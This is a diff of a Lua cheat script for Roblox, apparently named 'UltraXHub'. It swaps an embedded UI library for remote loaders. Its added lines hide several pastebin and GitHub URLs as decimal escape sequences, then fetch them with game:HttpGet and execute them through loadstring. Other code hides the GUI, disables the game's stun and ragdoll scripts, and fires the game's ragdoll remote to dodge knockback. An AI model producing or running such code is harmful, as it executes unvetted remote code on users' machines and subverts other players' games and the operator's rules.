-                local r = New("Frame", { Size = UDim2.new(0, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.XY, BackgroundTransparency = 1, LayoutOrder = 1, Parent = Cn },
-                    { List(Enum.FillDirection.Horizontal, 10, nil, Enum.VerticalAlignment.Center) })
-                Tt = New("TextLabel", { Text = o.Title, AutomaticSize = Enum.AutomaticSize.XY, BackgroundTransparency = 1, TextSize = 17, FontFace = FF("SemiBold"), TextColor3 = tc2, LayoutOrder = 1, Parent = r })
-                if o.Icon then New("TextLabel", { Text = o.Icon, Size = UDim2.fromOffset(18, 18), BackgroundTransparency = 1, TextSize = 16, TextColor3 = tc2, LayoutOrder = 2, Parent = r }) end
-            else
-                List(nil, 6).Parent = Cn
-                Tt = New("TextLabel", { Text = o.Title, Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, TextSize = 17, FontFace = FF("SemiBold"),
-                    TextWrapped = true, TextXAlignment = Enum.TextXAlignment.Left, TextColor3 = tc2, LayoutOrder = 1, Parent = Cn })
-                if o.Icon then
-                    New("TextLabel", { Text = o.Icon, Size = UDim2.fromOffset(18, 18), AnchorPoint = Vector2.new(1, .5), Position = UDim2.new(1, 0, .5, 0), BackgroundTransparency = 1, TextSize = 16, TextColor3 = tc2, Parent = E })
-                end
-            end
-            if o.Desc then
-                Dd = New("TextLabel", { Text = o.Desc, Size = UDim2.new(1, 0, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, TextSize = 15, TextTransparency = 0.3,
-                    TextWrapped = true, TextXAlignment = center and Enum.TextXAlignment.Center or Enum.TextXAlignment.Left, TextColor3 = tc2, LayoutOrder = 2, Parent = Cn })
-            end
-            if o.Click then
-                local base = colored and 0.05 or 0.93
-                E.MouseEnter:Connect(function() tw(E, 0.1, { BackgroundTransparency = colored and 0.15 or 0.88 }) end)
-                E.MouseLeave:Connect(function() tw(E, 0.1, { BackgroundTransparency = base }) end)
-            end
-            return E, Cn
-        end
-        -- Caja estilo "input" (fondo amarillo translúcido + contorno)
-        local function box(parent, w, h, asButton)
-            local b = New(asButton and "TextButton" or "Frame", { Size = UDim2.fromOffset(w, h), AnchorPoint = Vector2.new(1, .5), Position = UDim2.new(1, 0, .5, 0),
-                BackgroundColor3 = C.PH, BackgroundTransparency = 0.85, Text = asButton and "" or nil, Parent = parent },
-                { Corner(10), New("UIStroke", { Thickness = 1, Color = C.WHITE, Transparency = 0.8 }) })
-            New("Frame", { Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 0.95, Parent = b }, { Corner(10) })
-            return b
-        end
-
-        function T:Divider()
-            local d = New("Frame", { Size = UDim2.new(1, 0, 0, 7), BackgroundTransparency = 1, LayoutOrder = nextOrder(), Parent = T.Container })
-            New("Frame", { Size = UDim2.new(1, 0, 0, 1), AnchorPoint = Vector2.new(0, .5), Position = UDim2.new(0, 0, .5, 0), BackgroundColor3 = C.TEXT, BackgroundTransparency = 0.9, Parent = d })
-            return d
-        end
-
-        function T:Button(o)
-            local E = element({ Title = o.Title or "Button", Desc = o.Desc, Color = o.Color, Click = true, Justify = o.Justify, Icon = "👆", Offset = (o.Justify == "Center") and 0 or 30 })
-            E.MouseButton1Click:Connect(function() safe(o.Callback) end)
-            local obj = {}
-            function obj:Destroy() E:Destroy() end
-            return obj
-        end
-
-        function T:Toggle(o)
-            local obj = { Value = o.Value == true, Callback = o.Callback, __type = "Toggle" }
-            local E = element({ Title = o.Title or "Toggle", Desc = o.Desc, Offset = 52 })
-            local track = New("Frame", { Size = UDim2.fromOffset(41, 24), AnchorPoint = Vector2.new(1, .5), Position = UDim2.new(1, 0, .5, 0), BackgroundColor3 = C.TEXT, BackgroundTransparency = 0.85, Parent = E }, { Corner(12) })
-            local layer = New("Frame", { Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1, Parent = track }, { Corner(12), Grad(C.TOG0, C.TOG1, 45) })
-            local knob = New("Frame", { Size = UDim2.fromOffset(20, 20), AnchorPoint = Vector2.new(0, .5), Position = UDim2.new(0, 2, .5, 0), Parent = track }, { Corner(10) })
-            local hit = New("TextButton", { Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1, Text = "", Parent = track })
-            local function apply(v, instant)
-                local pos = UDim2.new(0, v and 19 or 2, .5, 0)
-                if instant then
-                    knob.Position = pos; layer.BackgroundTransparency = v and 0 or 1
-                else
-                    tw(knob, 0.2, { Position = pos }, Enum.EasingStyle.Back)
-                    tw(layer, 0.1, { BackgroundTransparency = v and 0 or 1 })
-                end
-            end
-            function obj:Set(v, fire, instant)
-                v = v and true or false
-                obj.Value = v
-                apply(v, instant)
-                if fire ~= false then task.spawn(safe, obj.Callback, v) end
-            end
-            apply(obj.Value, true)
-            hit.MouseButton1Click:Connect(function() obj:Set(not obj.Value) end)
-            return obj
-        end
-
-        function T:Input(o)
-            local obj = { Value = tostring(o.Value or ""), Callback = o.Callback, __type = "Input" }
-            local E = element({ Title = o.Title or "Input", Desc = o.Desc, Offset = 150 })
-            local b = box(E, 140, 36)
-            local tb = New("TextBox", { Size = UDim2.new(1, -24, 1, 0), Position = UDim2.new(0, 12, 0, 0), BackgroundTransparency = 1, Text = obj.Value, TextSize = 17,
-                TextXAlignment = Enum.TextXAlignment.Left, ClearTextOnFocus = false, PlaceholderText = o.Placeholder or "Enter Text...", PlaceholderColor3 = C.PH, ClipsDescendants = true, Parent = b })
-            function obj:Set(v) obj.Value = tostring(v or ""); tb.Text = obj.Value; safe(obj.Callback, obj.Value) end
-            tb.FocusLost:Connect(function() obj.Value = tb.Text; safe(obj.Callback, tb.Text) end)
-            safe(obj.Callback, obj.Value)
-            return obj
-        end
-
-        function T:Keybind(o)
-            local obj = { Value = o.Value or "F", Callback = o.Callback, Picking = false, __type = "Keybind" }
-            local E = element({ Title = o.Title or "Keybind", Desc = o.Desc, Offset = 85, Click = true })
-            local b = New("Frame", { Size = UDim2.new(0, 0, 0, 36), AutomaticSize = Enum.AutomaticSize.X, AnchorPoint = Vector2.new(1, .5), Position = UDim2.new(1, 0, .5, 0),
-                BackgroundColor3 = C.PH, BackgroundTransparency = 0.85, Parent = E }, { Corner(10), New("UIStroke", { Thickness = 1, Color = C.WHITE, Transparency = 0.8 }), Pad(0, 12, 12, 0) })
-            local lbl = New("TextLabel", { Text = obj.Value, AutomaticSize = Enum.AutomaticSize.XY, Size = UDim2.new(0, 0, 1, 0), BackgroundTransparency = 1, TextSize = 17, Parent = b })
-            function obj:Set(v) obj.Value = v; lbl.Text = v end
-            local pick
-            E.MouseButton1Click:Connect(function()
-                if obj.Picking then return end
-                obj.Picking = true; lbl.Text = "..."
-                pick = UIS.InputBegan:Connect(function(i)
-                    local name
-                    if i.UserInputType == Enum.UserInputType.Keyboard then
-                        if i.KeyCode == Enum.KeyCode.Escape then name = obj.Value else name = i.KeyCode.Name end
-                    elseif i.UserInputType == Enum.UserInputType.MouseButton2 then name = "MouseRight" end
-                    if name then
-                        pick:Disconnect(); obj.Picking = false; obj.Value = name; lbl.Text = name
-                    end
-                end)
-                W._conns[#W._conns + 1] = pick
-            end)
-            conn(UIS.InputBegan:Connect(function(i, gp)
-                if gp or obj.Picking or UIS:GetFocusedTextBox() then return end
-                if i.UserInputType == Enum.UserInputType.Keyboard and i.KeyCode.Name == obj.Value then
-                    safe(obj.Callback, i.KeyCode.Name)
-                end
-            end))
-            return obj
-        end
-
-        function T:Dropdown(o)
-            local obj = { Values = o.Values or {}, Value = o.Value, Multi = o.Multi == true, AllowNone = o.AllowNone, Callback = o.Callback, Opened = false, __type = "Dropdown" }
-            if obj.Multi then
-                if type(obj.Value) == "string" then obj.Value = { obj.Value } elseif type(obj.Value) ~= "table" then obj.Value = {} end
-            end
-            local E = element({ Title = o.Title or "Dropdown", Desc = o.Desc, Offset = 150 })
-            local b = box(E, 140, 36, true)
-            local lbl = New("TextLabel", { Size = UDim2.new(1, -36, 1, 0), Position = UDim2.new(0, 12, 0, 0), BackgroundTransparency = 1, TextSize = 17, TextXAlignment = Enum.TextXAlignment.Left,
-                TextTruncate = Enum.TextTruncate.AtEnd, Text = "--", Parent = b })
-            New("TextLabel", { Text = "▾", Size = UDim2.fromOffset(20, 20), AnchorPoint = Vector2.new(1, .5), Position = UDim2.new(1, -8, .5, 0), BackgroundTransparency = 1, TextSize = 16, TextColor3 = C.ICON, Parent = b })
-
-            local function nameOf(v) return type(v) == "table" and (v.Title or v.Name) or v end
-            local function isSel(name)
-                if obj.Multi then
-                    for _, v in ipairs(obj.Value) do if nameOf(v) == name then return true end end
-                    return false
-                end
-                return obj.Value ~= nil and nameOf(obj.Value) == name
-            end
-            local function display()
-                if obj.Multi then
-                    local l = {}
-                    for _, v in ipairs(obj.Values) do local n = nameOf(v); if isSel(n) then l[#l + 1] = tostring(n) end end
-                    lbl.Text = #l > 0 and table.concat(l, ", ") or "--"
-                else
-                    local n = obj.Value ~= nil and nameOf(obj.Value) or nil
-                    lbl.Text = (n and n ~= "") and tostring(n) or "--"
-                end
-            end
-            local function fire() display(); task.spawn(safe, obj.Callback, obj.Value) end
-
-            -- menú
-            local wrap, list, items = nil, nil, {}
-            local outside
-            local function build()
-                for _, it in ipairs(items) do it.btn:Destroy() end
-                items = {}
-                if not list then return end
-                for idx, v in ipairs(obj.Values) do
-                    local name = nameOf(v)
-                    local sel = isSel(name)
-                    local btn = New("TextButton", { Size = UDim2.new(1, 0, 0, 36), BackgroundColor3 = C.ITEM, BackgroundTransparency = sel and 0.67 or 1, Text = "", LayoutOrder = idx, Parent = list },
-                        { Corner(10), Pad(0, 10, 10, 0) })
-                    local tl = New("TextLabel", { Text = tostring(name), Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1, TextSize = 15, TextXAlignment = Enum.TextXAlignment.Left,
-                        TextTruncate = Enum.TextTruncate.AtEnd, TextTransparency = sel and 0 or 0.4, Parent = btn })
-                    local it = { btn = btn, label = tl, name = name, orig = v }
-                    items[#items + 1] = it
-                    btn.MouseButton1Click:Connect(function()
-                        if obj.Multi then
-                            if not isSel(name) then
-                                table.insert(obj.Value, v)
-                            else
-                                if not obj.AllowNone and #obj.Value == 1 then return end
-                                for k, x in ipairs(obj.Value) do if nameOf(x) == name then table.remove(obj.Value, k); break end end
-                            end
-                        else
-                            obj.Value = v
-                        end
-                        for _, o2 in ipairs(items) do
-                            local s2 = isSel(o2.name)
-                            tw(o2.btn, 0.1, { BackgroundTransparency = s2 and 0.67 or 1 })
-                            tw(o2.label, 0.1, { TextTransparency = s2 and 0 or 0.4 })
-                        end
-                        fire()
-                    end)
-                end
-            end
-            local function place()
-                if not wrap then return end
-                local s = S.Scale
-                local ap, as = b.AbsolutePosition, b.AbsoluteSize
-                local n = #obj.Values
-                local h = math.min(400, math.max(46, n * 41 + 5 + 10))
-                local w = 250
-                local x = ap.X + as.X
-                local y = ap.Y + as.Y + 6
-                local v = viewport()
-                if y + h * s > v.Y - 8 then y = math.max(8, v.Y - 8 - h * s) end
-                x = math.max(w * s + 8, math.min(x, v.X - 8))
-                wrap.Position = UDim2.fromOffset(x, y)
-                wrap.Size = UDim2.fromOffset(w * s, h * s)
-                wrap.Menu.Size = UDim2.fromOffset(w, h)
-                wrap.Menu.UIScale.Scale = s
-            end
-            local posConn
-            function obj:Open()
-                if obj.Opened then return end
-                if ddOpen and ddOpen ~= obj then pcall(ddOpen.Close, ddOpen) end
-                ensureDd()
-                if not wrap then
-                    wrap = New("Frame", { AnchorPoint = Vector2.new(1, 0), BackgroundTransparency = 1, Parent = ddGui })
-                    local menu = New("Frame", { Name = "Menu", BackgroundTransparency = 0.02, Parent = wrap }, { Corner(15), Grad(C.BG0, C.BG1, 90), New("UIScale", { Scale = 1 }),
-                        New("UIStroke", { Thickness = 1, Color = C.WHITE, Transparency = 0.88 }) })
-                    list = New("ScrollingFrame", { Size = UDim2.new(1, 0, 1, 0), BackgroundTransparency = 1, ScrollBarThickness = 0, CanvasSize = UDim2.new(0, 0, 0, 0),
-                        AutomaticCanvasSize = Enum.AutomaticSize.Y, Parent = menu }, { Pad(5), List(nil, 5) })
-                    build()
-                end
-                obj.Opened = true; ddOpen = obj
-                wrap.Visible = true
-                place()
-                wrap.Menu.Size = UDim2.new(0, 250, 0, 0)
-                local fullH = math.min(400, math.max(46, #obj.Values * 41 + 15))
-                tw(wrap.Menu, 0.12, { Size = UDim2.fromOffset(250, fullH) }, Enum.EasingStyle.Quart)
-                posConn = b:GetPropertyChangedSignal("AbsolutePosition"):Connect(place)
-                task.delay(0.15, function()
-                    if not obj.Opened then return end
-                    outside = UIS.InputBegan:Connect(function(i)
-                        if not isPress(i) then return end
-                        local p = i.Position
-                        local function inside(g) local a, z = g.AbsolutePosition, g.AbsoluteSize; return p.X >= a.X and p.X <= a.X + z.X and p.Y >= a.Y and p.Y <= a.Y + z.Y end
-                        if not inside(b) and not inside(wrap) then obj:Close() end
-                    end)
-                end)
-            end
-            function obj:Close()
-                if not obj.Opened then return end
-                obj.Opened = false
-                if ddOpen == obj then ddOpen = nil end
-                if posConn then posConn:Disconnect(); posConn = nil end
-                if outside then outside:Disconnect(); outside = nil end
-                if wrap then wrap.Visible = false end
-            end
-            function obj:Refresh(vals)
-                if vals then obj.Values = vals end
-                build(); fire()
-                if obj.Opened then place() end
-            end
-            function obj:Select(v)
-                if v then obj.Value = v else obj.Value = obj.Multi and {} or nil end
-                obj:Refresh()
-            end
-            function obj:SetValue(v) obj:Select(v) end
-            b.MouseButton1Click:Connect(function() if obj.Opened then obj:Close() else obj:Open() end end)
-            fire()
-            return obj
-        end
-
-        return T
-    end
-
-    function W:OnDestroy(cb) W._onDestroy = cb end
-    function W:Destroy()
-        if W.Destroyed then return end
-        W.Destroyed = true
-        W:_closeDropdown()
-        for _, c in ipairs(W._conns) do pcall(function() c:Disconnect() end) end
-        pcall(function() gui:Destroy() end)
-        pcall(function() ddGui:Destroy() end)
-        if W._onDestroy then task.spawn(safe, W._onDestroy) end
-    end
-
-    mount(gui)
-    -- animación de entrada
-    S.Scale = scale * 0.92
-    tw(S, 0.25, { Scale = scale })
-    return W
-end
-
-return UI
-
-end)()
+-- ===== CARGADORES =====
+local _L={
+def="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\49\90\67\113\70\68\97\70",
+emo="\104\116\116\112\115\58\47\47\114\97\119\46\103\105\116\104\117\98\117\115\101\114\99\111\110\116\101\110\116\46\99\111\109\47\55\121\100\55\47\72\117\98\47\114\101\102\115\47\104\101\97\100\115\47\66\114\97\110\99\104\47\71\85\73\83\47\69\109\111\116\101\115\46\108\117\97",
+por="\104\116\116\112\115\58\47\47\112\97\115\116\101\102\121\46\97\112\112\47\100\88\84\113\113\72\48\84\47\114\97\119",
+fus="\104\116\116\112\115\58\47\47\114\97\119\46\103\105\116\104\117\98\117\115\101\114\99\111\110\116\101\110\116\46\99\111\109\47\106\97\107\101\45\117\108\116\114\111\110\47\66\97\110\103\115\45\121\45\97\117\116\111\45\102\97\114\109\115\47\114\101\102\115\47\104\101\97\100\115\47\109\97\105\110\47\70\117\115\105\111\110\85\66\97\110\103\86\56\46\116\120\116",
+cht="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\54\66\80\50\90\101\49\119",
+agh="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\101\101\120\110\85\103\113\85",
+esp="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\119\100\120\102\55\71\97\55",
+art="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\75\71\81\90\113\102\67\84",
+gem="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\50\106\107\70\84\74\110\76",
+fly="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\65\74\89\113\115\115\99\82",
+inv="\104\116\116\112\115\58\47\47\112\97\115\116\101\98\105\110\46\99\111\109\47\114\97\119\47\81\81\50\88\67\53\55\106",
+ui="\104\116\116\112\115\58\47\47\114\97\119\46\103\105\116\104\117\98\117\115\101\114\99\111\110\116\101\110\116\46\99\111\109\47\70\111\111\116\97\103\101\115\117\115\47\87\105\110\100\85\73\47\109\97\105\110\47\100\105\115\116\47\109\97\105\110\46\108\117\97"}
+local function _ld(u) return loadstring(game:HttpGet(u))() end
+local _v9=_ld(_L.ui)
 -- ===== NOTIFICACIONES CON DELAY =====
 local _lastNotif = 0
 local function _notif(t, c, d)
-    if tick() - _lastNotif < 2 then return end
-    _lastNotif = tick()
-    pcall(function() _v9:Notify({Title=t, Content=c, Duration=d or 3}) end) end
--- MOTOR DE SEGURIDAD Y ENRUTAMIENTO DE INTERFAZ
--- ==========================================
+ if tick() - _lastNotif < 2 then return end
+ _lastNotif = tick()
+ pcall(function() _v9:Notify({Title=t, Content=c, Duration=d or 3}) end) end
 local function GetSecureContainer()
-    if gethui then
-        return gethui()
-    elseif get_hidden_gui then
-        return get_hidden_gui() end
-    local success, coreGui = pcall(function()
-        return game:GetService("CoreGui") end)
-    if success and coreGui then
-        return coreGui end
-    return _v8:WaitForChild("PlayerGui") end
-
-local _s1={AR=false,IJ=false,WS={E=false,V=16},TP={E=false,V=1},NC=false,UI={K="RightShift"},KB={D="P",R="L"},ER={E=false,HT=6,TD=66,WT=0.3,HC=0,LHT=0,IT=false,RT=3,Db=0.08},MB={D=false}}
-local _b1,_c1,_c2,_c3,_c4,_c5,_c6,_c7,_c8,_c9=true,nil,nil,nil,nil,nil,nil,nil,nil,nil
-
-local _disabledScripts = {}
-local _charAddedConn = nil
-local _extra = {}
-local _arCfg = { RingCenter = Vector3.new(0, 5, 0), RingRadius = 30, Anchored = false, ConstantMode = false }
-local _arProtectUntil = 0
-local _wsConnAR = nil
+ if gethui then
+  return gethui()
+ elseif get_hidden_gui then
+  return get_hidden_gui() end
+ local success, coreGui = pcall(function()
+  return game:GetService("CoreGui") end)
+ if success and coreGui then
+  return coreGui end
+ return _v8:WaitForChild("PlayerGui") end
+-- ===== VALORES POR DEFECTO =====
+local _DEF={WS=16,TP=1,RAD=30}
+local _s1={AR=false,IJ=false,WS={E=false,V=_DEF.WS},TP={E=false,V=_DEF.TP},NC=false,UI={K="RightShift"},KB={D="P",R="L"},ER={E=false,HT=6,TD=66,WT=0.3,HC=0,LHT=0,IT=false,RT=3,Db=0.08},MB={D=false}}
+local _b1,_c1,_c2,_c3,_c4,_c5,_c6,_c7,_c9=true,nil,nil,nil,nil,nil,nil,nil,nil
+local _disabledScripts,_charAddedConn,_extra={},nil,{}
+local _arCfg={RingCenter=Vector3.new(0,5,0),RingRadius=_DEF.RAD,Anchored=false,ConstantMode=false}
+local _arProtectUntil,_wsConnAR=0,nil
 -- ===== GUARDADO DE MOVILIDAD =====
-local _mvFile, _mvOn, _mvReady, _mvLast = "UltraXHub/Movilidad.json", false, false, ""
-local function _mvRead()
-    local ok, res = pcall(function()
-        if isfile and readfile and isfile(_mvFile) then return _v7:JSONDecode(readfile(_mvFile)) end end)
-    if ok and type(res) == "table" then return res end
-    if type(_G[HUB_ID.."_Mv"]) == "table" then return _G[HUB_ID.."_Mv"] end
-    return {} end
-local function _mvWrite(d)
-    _G[HUB_ID.."_Mv"] = d
-    pcall(function()
-        if writefile then
-            if makefolder and isfolder and not isfolder("UltraXHub") then makefolder("UltraXHub") end
-            writefile(_mvFile, _v7:JSONEncode(d)) end end) end
+local function _wf(f,d)
+ pcall(function()
+  if writefile then
+   if makefolder and isfolder and not isfolder("UltraXHub") then makefolder("UltraXHub") end
+   writefile(f,_v7:JSONEncode(d)) end end) end
+local function _rf(f,k)
+ local ok,r=pcall(function()
+  if isfile and readfile and isfile(f) then return _v7:JSONDecode(readfile(f)) end end)
+ if ok and type(r)=="table" then return r end
+ return _G[HUB_ID..k] end
+local _mvFile,_mvOn,_mvReady,_mvLast="UltraXHub/Movilidad.json",false,false,""
+local function _mvWrite(d) _G[HUB_ID.."_Mv"]=d; _wf(_mvFile,d) end
 local function _mvSave(force)
-    if not _mvOn then return end
-    local d = {on=true, ws=_s1.WS.V, wse=_s1.WS.E, tp=_s1.TP.V, tpe=_s1.TP.E, ar=_s1.AR, er=_s1.ER.E, ij=_s1.IJ, nc=_s1.NC}
-    local sig = _v7:JSONEncode(d)
-    if force or sig ~= _mvLast then _mvLast = sig; _mvWrite(d) end end
-local _mvS = _mvRead()
-if _mvS.on == true then
-    _mvOn = true
-    if tonumber(_mvS.ws) then _s1.WS.V = tonumber(_mvS.ws) end
-    if tonumber(_mvS.tp) then _s1.TP.V = tonumber(_mvS.tp) end
-    _s1.WS.E = _mvS.wse == true; _s1.TP.E = _mvS.tpe == true
-    _s1.AR = _mvS.ar == true; _s1.ER.E = _mvS.er == true
-    _s1.IJ = _mvS.ij == true; _s1.NC = _mvS.nc == true end
-
+ if not _mvOn then return end
+ local d={on=true,ws=_s1.WS.V,wse=_s1.WS.E,tp=_s1.TP.V,tpe=_s1.TP.E,ar=_s1.AR,er=_s1.ER.E,ij=_s1.IJ,nc=_s1.NC}
+ local sig=_v7:JSONEncode(d)
+ if force or sig~=_mvLast then _mvLast=sig; _mvWrite(d) end end
+local _mvS=_rf(_mvFile,"_Mv")
+if type(_mvS)~="table" then _mvS={} end
+if _mvS.on==true then
+ _mvOn=true
+ if tonumber(_mvS.ws) then _s1.WS.V=tonumber(_mvS.ws) end
+ if tonumber(_mvS.tp) then _s1.TP.V=tonumber(_mvS.tp) end
+ _s1.WS.E=_mvS.wse==true; _s1.TP.E=_mvS.tpe==true
+ _s1.AR=_mvS.ar==true; _s1.ER.E=_mvS.er==true
+ _s1.IJ=_mvS.ij==true; _s1.NC=_mvS.nc==true end
 local function disableBadScripts(char)
-    if not char then return end
-    for _, obj in ipairs(char:GetDescendants()) do
-        if obj:IsA("LocalScript") then
-            local name = obj.Name:lower()
-            if name:find("stun") or name:find("fall") or name:find("ragdoll") then
-                if not obj.Disabled then
-                    obj.Disabled = true
-                    table.insert(_disabledScripts, obj) end end end end end
-
+ if not char then return end
+ for _, obj in ipairs(char:GetDescendants()) do
+  if obj:IsA("LocalScript") then
+   local name = obj.Name:lower()
+   if name:find("stun") or name:find("fall") or name:find("ragdoll") then
+    if not obj.Disabled then
+     obj.Disabled = true
+     table.insert(_disabledScripts, obj) end end end end end
 local function enableBadScripts()
-    for _, obj in ipairs(_disabledScripts) do
-        if obj and obj.Parent then
-            pcall(function() obj.Disabled = false end) end end
-    table.clear(_disabledScripts) end
-
+ for _, obj in ipairs(_disabledScripts) do
+  if obj and obj.Parent then
+   pcall(function() obj.Disabled = false end) end end
+ table.clear(_disabledScripts) end
 local function _f1(st)
-    _s1.AR = st
-    local ev = _v5:FindFirstChild("Events")
-    if ev then ev = ev:FindFirstChild("RagdollState") end
-    if st then
-        if _c3 then _c3:Disconnect(); _c3 = nil end
-        if _wsConnAR then _wsConnAR:Disconnect(); _wsConnAR = nil end
-        local badStates = {
+ _s1.AR = st
+ local ev = _v5:FindFirstChild("Events")
+ if ev then ev = ev:FindFirstChild("RagdollState") end
+ if st then
+  if _c3 then _c3:Disconnect(); _c3 = nil end
+  if _wsConnAR then _wsConnAR:Disconnect(); _wsConnAR = nil end
+  local badStates = {
 [Enum.HumanoidStateType.Physics] = true,
 [Enum.HumanoidStateType.FallingDown] = true,
 [Enum.HumanoidStateType.GettingUp] = true,
 [Enum.HumanoidStateType.Ragdoll] = false
-        }
-        local ST_R, ST_F = Enum.HumanoidStateType.Ragdoll, Enum.HumanoidStateType.FallingDown
-        local _aChar, _aH, _aHRP = nil, nil, nil
-        local _nearMelee, _nearPush, _scanT, lastFire, _blocked = false, false, 0, 0, false
-        local function isInsideRing(pos)
-            local c, r = _arCfg.RingCenter, _arCfg.RingRadius
-            local dx, dz = pos.X - c.X, pos.Z - c.Z
-            return dx * dx + dz * dz <= r * r end
-        local function triggerProtection(sec)
-            local t = tick() + sec
-            if t > _arProtectUntil then _arProtectUntil = t end end
-        local function scan(myPos)
-            local m, p = false, false
-            for _, pl in ipairs(_v1:GetPlayers()) do
-                if pl ~= _v8 and pl.Character then
-                    local hrp = pl.Character:FindFirstChild("HumanoidRootPart")
-                    if hrp then
-                        local d = (hrp.Position - myPos).Magnitude
-                        if d <= 20 and not p then
-                            for _, it in ipairs(pl.Character:GetChildren()) do
-                                if it:IsA("Tool") then
-                                    local n = it.Name:lower()
-                                    if n:find("push", 1, true) or n:find("rpg", 1, true) or n:find("rocket", 1, true) then p = true break end end end end
-                        if d <= 9 and not m then
-                            local hum = pl.Character:FindFirstChildOfClass("Humanoid")
-                            if hum and hum.Health > 0 then m = true end end end end
-                if m and p then break end end
-            _nearMelee, _nearPush = m, p end
-        local function refreshScan(pos)
-            local now = os.clock()
-            if now - _scanT >= 0.1 then _scanT = now; scan(pos) end end
-        local function setBlock(h, on)
-            if h:GetStateEnabled(ST_R) == on then h:SetStateEnabled(ST_R, not on) end
-            if h:GetStateEnabled(ST_F) == on then h:SetStateEnabled(ST_F, not on) end end
-        local function protect(h)
-            setBlock(h, true)
-            _blocked = true
-            if badStates[h:GetState()] then h:ChangeState(Enum.HumanoidStateType.Running) end
-            if h.PlatformStand then h.PlatformStand = false end
-            if ev then
-                local now = os.clock()
-                if now - lastFire >= 0.1 then
-                    lastFire = now
-                    pcall(ev.FireServer, ev, false) end end end
-        _wsConnAR = workspace.DescendantAdded:Connect(function(obj)
-            if not _s1.AR or _arCfg.ConstantMode then return end
-            local isExp = obj:IsA("Explosion")
-            if not isExp and not obj:IsA("BasePart") then return end
-            if _arProtectUntil - tick() >= 2.5 then return end
-            local hrp = _aHRP
-            if not hrp or not hrp.Parent then return end
-            local myPos = hrp.Position
-            if _nearMelee and isInsideRing(myPos) then return end
-            if isExp then
-                if (obj.Position - myPos).Magnitude <= 35 then triggerProtection(2.5) end
-            else
-                local o = obj.Position - myPos
-                if o.X * o.X + o.Y * o.Y + o.Z * o.Z > 3600 then return end
-                local nm = obj.Name:lower()
-                local isProj = nm:find("rocket", 1, true) or nm:find("rpg", 1, true) or nm:find("missile", 1, true) or nm:find("ball", 1, true) or nm:find("rock", 1, true) or nm:find("prop", 1, true)
-                if obj.Anchored and not isProj then return end
-                task.defer(function()
-                    if obj and obj.Parent and hrp and hrp.Parent then
-                        local d = (obj.Position - hrp.Position).Magnitude
-                        local sp = obj.AssemblyLinearVelocity.Magnitude
-                        if d <= 25 and (isProj or sp >= 35) then triggerProtection(2.0) end end end) end end)
-        _c3 = _v3.Heartbeat:Connect(function()
-            if not _s1.AR then return end
-            local char = _v8.Character
-            if not char then return end
-            if char ~= _aChar or not _aH or not _aH.Parent or not _aHRP or not _aHRP.Parent then
-                _aChar = char
-                _aH = char:FindFirstChildOfClass("Humanoid")
-                _aHRP = char:FindFirstChild("HumanoidRootPart")
-                _blocked = false end
-            local hrp, h = _aHRP, _aH
-            if not hrp or not h then return end
-            if _arCfg.ConstantMode then protect(h) return end
-            local myPos = hrp.Position
-            refreshScan(myPos)
-            local allowNow = _nearMelee and isInsideRing(myPos) and not _nearPush
-            if _nearPush then triggerProtection(1.5) end
-            if not allowNow and badStates[h:GetState()] then triggerProtection(1.5) end
-            if not allowNow and tick() < _arProtectUntil then protect(h)
-            elseif _blocked then _blocked = false; setBlock(h, false) end end)
-        disableBadScripts(_v8.Character)
-        if _charAddedConn then _charAddedConn:Disconnect() end
-        _charAddedConn = _v8.CharacterAdded:Connect(function(char)
-            if _s1.AR then
-                for i = #_disabledScripts, 1, -1 do
-                    local s = _disabledScripts[i]
-                    if not s or not s.Parent then table.remove(_disabledScripts, i) end end
-                task.wait(1.5)
-                disableBadScripts(char) end end)
-    else
-        if _c3 then _c3:Disconnect(); _c3 = nil end
-        if _wsConnAR then _wsConnAR:Disconnect(); _wsConnAR = nil end
-        if _charAddedConn then _charAddedConn:Disconnect(); _charAddedConn = nil end
-        _arProtectUntil = 0
-        if _v8.Character then
-            local h = _v8.Character:FindFirstChildOfClass("Humanoid")
-            if h then
-                h:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, true)
-                h:SetStateEnabled(Enum.HumanoidStateType.FallingDown, true) end end
-        enableBadScripts() end end
-
+  }
+  local ST_R, ST_F = Enum.HumanoidStateType.Ragdoll, Enum.HumanoidStateType.FallingDown
+  local _aChar, _aH, _aHRP = nil, nil, nil
+  local _nearMelee, _nearPush, _scanT, lastFire, _blocked = false, false, 0, 0, false
+  local function isInsideRing(pos)
+   local c, r = _arCfg.RingCenter, _arCfg.RingRadius
+   local dx, dz = pos.X - c.X, pos.Z - c.Z
+   return dx * dx + dz * dz <= r * r end
+  local function triggerProtection(sec)
+   local t = tick() + sec
+   if t > _arProtectUntil then _arProtectUntil = t end end
+  local function scan(myPos)
+   local m, p = false, false
+   for _, pl in ipairs(_v1:GetPlayers()) do
+    if pl ~= _v8 and pl.Character then
+     local hrp = pl.Character:FindFirstChild("HumanoidRootPart")
+     if hrp then
+      local d = (hrp.Position - myPos).Magnitude
+      if d <= 20 and not p then
+       for _, it in ipairs(pl.Character:GetChildren()) do
+        if it:IsA("Tool") then
+         local n = it.Name:lower()
+         if n:find("push", 1, true) or n:find("rpg", 1, true) or n:find("rocket", 1, true) then p = true break end end end end
+      if d <= 9 and not m then
+       local hum = pl.Character:FindFirstChildOfClass("Humanoid")
+       if hum and hum.Health > 0 then m = true end end end end
+    if m and p then break end end
+   _nearMelee, _nearPush = m, p end
+  local function refreshScan(pos)
+   local now = os.clock()
